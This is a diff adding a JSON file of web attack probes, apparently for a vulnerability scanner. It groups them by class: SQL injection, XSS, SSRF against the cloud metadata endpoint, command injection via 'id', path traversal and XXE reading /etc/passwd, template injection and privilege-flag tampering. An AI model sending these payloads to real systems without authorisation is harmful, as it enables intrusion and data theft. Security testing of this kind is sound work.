@@ -1,0 +1,12 @@
+{
+  "sqli": ["'", "1' OR '1'='1", "1\" OR \"1\"=\"1", "1' AND SLEEP(3)-- ", "1' UNION SELECT NULL-- "],
+  "xss": ["<script>alert(1)</script>", "\"><svg/onload=alert(1)>", "'><img src=x onerror=alert(1)>", "javascript:alert(1)"],
+  "ssrf": ["http://169.254.169.254/latest/meta-data/", "http://127.0.0.1:80/", "http://[::1]/", "http://2130706433/"],
+  "idor": ["1", "2", "0", "-1"],
+  "auth": ["admin=true", "role=admin", "is_admin=1"],
+  "open_redirect": ["//example.com/", "https://example.com/", "/\\example.com/", "//example.com/%2f.."],
+  "ssti": ["{{7*7}}", "${7*7}", "<%= 7*7 %>", "#{7*7}"],
+  "cmdi": [";id", "|id", "$(id)", "`id`"],
+  "lfi": ["../../../../etc/passwd", "....//....//etc/passwd", "/etc/passwd%00"],
+  "xxe": ["<!DOCTYPE x [<!ENTITY e SYSTEM \"file:///etc/passwd\">]><x>&e;</x>"]
+}
